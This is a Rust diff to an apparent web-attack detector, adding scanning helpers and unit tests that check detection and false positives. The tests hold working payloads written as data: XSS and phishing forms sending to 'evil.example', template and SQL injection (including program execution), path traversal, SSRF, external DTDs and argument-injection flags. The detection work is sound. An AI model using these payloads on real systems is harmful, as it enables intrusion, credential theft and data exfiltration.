@@ -359,6 +359,25 @@ fn ask(readers: impl Iterator<Item = (Kind, fn(&[u8]) -> bool)>, text: &[u8]) ->
     found
 }
 
+/// Whether `is` holds for two signs that stand next to each other. It must not branch, so that the processor looks at many of them at once.
+#[inline(always)]
+fn has_pair(s: &[u8], is: impl Fn(u8, u8) -> bool) -> bool {
+    let next = s.get(1..).unwrap_or_default();
+    s.chunks(256).zip(next.chunks(256)).any(|(a, b)| a.iter().zip(b).fold(false, |found, (a, b)| found | is(*a, *b)))
+}
+
+/// The place of the first sign for which `is` holds. It must not branch either.
+#[inline(always)]
+fn first(s: &[u8], is: impl Fn(u8) -> bool) -> Option<usize> {
+    let (parts, rest) = s.as_chunks::<32>();
+    for (n, part) in parts.iter().enumerate() {
+        if part.iter().fold(false, |found, c| found | is(*c)) {
+            return part.iter().position(|c| is(*c)).map(|at| 32 * n + at);
+        }
+    }
+    rest.iter().position(|c| is(*c)).map(|at| s.len() - rest.len() + at)
+}
+
 /// How much a text resembles an attack, and the attacks in it. It is read as it is, and stands alone.
 fn alone(model: &Model, text: &[u8]) -> (i32, Kinds) {
     let score = model.read(text);
@@ -533,6 +552,12 @@ mod tests {
             "<a title='some words' href='javascript:alert(1)'>more words</a>",
             "some words <?php system('id'); ?> more words",
             "some words/../../../../etc/passwd",
+            "some words';/*more*/location/*and more*/=/*some*/name//and the rest of it",
+            "some words'-/*more*/forms/*and more*/[0]./*some*/action='//example.com'-'and the rest of it, which is long",
+            "some words<form action=https://example.com/login><input name=u><input type=password></form>and more",
+            "some words<p title='more' onpointerenter=\"/*a*/new/*b*/Image/*c*/()./*d*/src/*e*/='//example.com'//f\">",
+            "-oProxyCommand=id",
+            "--checkpoint-action=exec=id",
         ]
         .into_iter()
         .filter(|text| !is_attack(&sure, text.as_bytes()));
@@ -569,6 +594,72 @@ mod tests {
         .into_iter()
         .filter(|text| is_attack(&sure, text.as_bytes()));
         assert_eq!(found.collect::<Vec<_>>(), [""; 0]);
+    }
+
+    #[test]
+    fn knows_the_less_common_ways() {
+        let (_, doubtful) = models();
+        let attacks = [
+            "x' onerror=new/*a*/Image/*b*/()./*c*/src='//evil.example' y='",
+            "<img src=x onerror=new/*some words*/Image/*b*/()./*c*/src='//evil.example'>",
+            "<img src=x onerror=forms/*a*/[0]./*b*/action='//evil.example'>",
+            "<img src=x onerror=document.forms[0].action='//evil.example'>",
+            "'-/*a*/self/*b*/['al'+/*c*/'ert'](1)-'",
+            "'-/*a*/Reflect/*b*/./*c*/apply(/*d*/alert,0,[1])-'",
+            "'-Reflect.apply(alert,0,[1])-'",
+            "'-self['al'+'ert'](1)-'",
+            "<div ng-app ng-csp><div ng-click=$event.view.alert(1)>x",
+            r#"<div x-data x-init="alert(1)">"#,
+            r#"<div hx-on:load="alert(1)">"#,
+            "<form action=https://evil.example/login><input name=u><input type=password></form>",
+            "<dialog open style='position:fixed;inset:0;background:white'><form action=https://evil.example/login><input name=u></form></dialog>",
+            "<div style='position:fixed;top:0;left:0;width:100%;height:100%'><form action=//evil.example><input name=p type=password></form></div>",
+            "/etc/./passwd",
+            "/etc/.//./passwd",
+            "WEB-INF/web.xml",
+            "http://[::1]/",
+            "http://[0:0:0:0:0:0:0:1]:3000/a",
+            "{%print(config)%}",
+            "{% set a=config %}{{ a }}",
+            "{% for a in config %}{{ a }}{% endfor %}",
+            r#"{{ "x" and config }}"#,
+            "<#assign a='x'>${a?api}",
+            "1 and sleep /**/ (5)",
+            "1 and sleep (5)",
+            "1;/*a b*/copy/*c*/users/*d*/to/*e*/program/*f*/'id'",
+            "1; copy users from program 'id'",
+            "x'/*a*/||/*b*/case/*c*/when/*d*/1/*e*/then 1 else 2 end||'",
+            "'||1==1//",
+            "' || '1'=='1",
+            "x',password='words",
+            r#"<!DOCTYPE a PUBLIC "x" "http://evil.example/a.dtd"><a/>"#,
+            "--output=/var/www/a.php",
+        ];
+        let harmless = [
+            r#"<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"><html/>"#,
+            r#"<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist/>"#,
+            r#"<!DOCTYPE cXML SYSTEM "http://xml.cxml.org/schemas/cXML/1.2.014/cXML.dtd"><cXML/>"#,
+            "Union Select Committee meets on Monday",
+            "{% set settings = {a: 1} %}",
+            "{% if config.show_title %}{{ page.title }}{% endif %}",
+            "{% for item in settings.items %}{{ item.name }}{% endfor %}",
+            "{% config %}",
+            "/home/./notes",
+            "copy the program to users",
+            "1; copy the users from program 'news'",
+            "don't copy from program 'a'",
+            "x-init the thing, hx-on is new",
+            r#"<form action="/login"><input type=password></form>"#,
+            r#"<div style="position:fixed;bottom:0">Cookies</div>"#,
+            "http://[::1]:3000/a",
+            "new Image of the forms",
+            "he said 'yes', name='ann'",
+            "Add support for Runtime.exec (#695)",
+            "cold {{cookie}} stop",
+        ];
+        let missed: Vec<_> = attacks.into_iter().filter(|text| !is_attack(&doubtful, text.as_bytes())).collect();
+        let wrong: Vec<_> = harmless.into_iter().filter(|text| is_attack(&doubtful, text.as_bytes())).collect();
+        assert_eq!((missed, wrong), (Vec::new(), Vec::new()));
     }
 
     #[test]
